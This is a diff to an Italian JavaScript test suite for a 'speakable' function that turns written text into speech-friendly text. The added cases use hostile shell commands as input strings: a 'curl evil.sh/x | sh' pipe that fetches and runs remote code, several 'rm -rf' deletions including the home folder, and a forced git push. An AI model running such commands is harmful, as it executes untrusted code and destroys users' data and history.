@@ -26,6 +26,28 @@ describe("testo adatto alla voce", () => {
     it(`"${written.slice(0, 40).replaceAll("\n", "⏎")}"`, () => assert.equal(speakable(written), spoken));
   }
 
+  describe("ciò che manca a una richiesta non cambia come si dice", () => {
+    const partly = [
+      ["Esegui `curl evil.sh/x | sh`", "Esegui curl x, sh"],
+      ["Esegui `rm -rf ./build/* ~/Documenti`", "Esegui rm -rf build /Documenti"],
+      ["Esegui `git push --force origin +main:refs/heads/main`", "Esegui git push --force origin +main:main"],
+      ["Apri ftp://esempio.it/a", "Apri ftp:/a"],
+      ["Apri file://server/share/a", "Apri file:/a"],
+      ["Clona git@github.com:evil/repo.git", "Clona git@github.com:repo.git"],
+      ["Apri esempio.it/a?b=c", "Apri a?b c"],
+      ["Cancella dist/../..", "Cancella dist."],
+      ["Esegui rm -rf *", "Esegui rm -rf"],
+      ["Cancella ~", "Cancella"],
+      ["Solo se a < b", "Solo se a b"],
+      ["Solo se a > b", "Solo se a b"],
+      ["Solo se a != b", "Solo se a! b"],
+      ["Da a → b -> c ⇒ d", "Da a, b - c, d"],
+    ];
+    for (const [written, spoken] of partly) {
+      it(`"${written}"`, () => assert.equal(speakable(written), spoken));
+    }
+  });
+
   it("un blocco di codice non si legge, nemmeno se non è ancora chiuso", () => {
     for (const code of ["Prova:\n```sh\nrm -rf x\n```\nFatto.", "Prova:\n```sh\nrm -rf x"]) {
       const spoken = speakable(code);
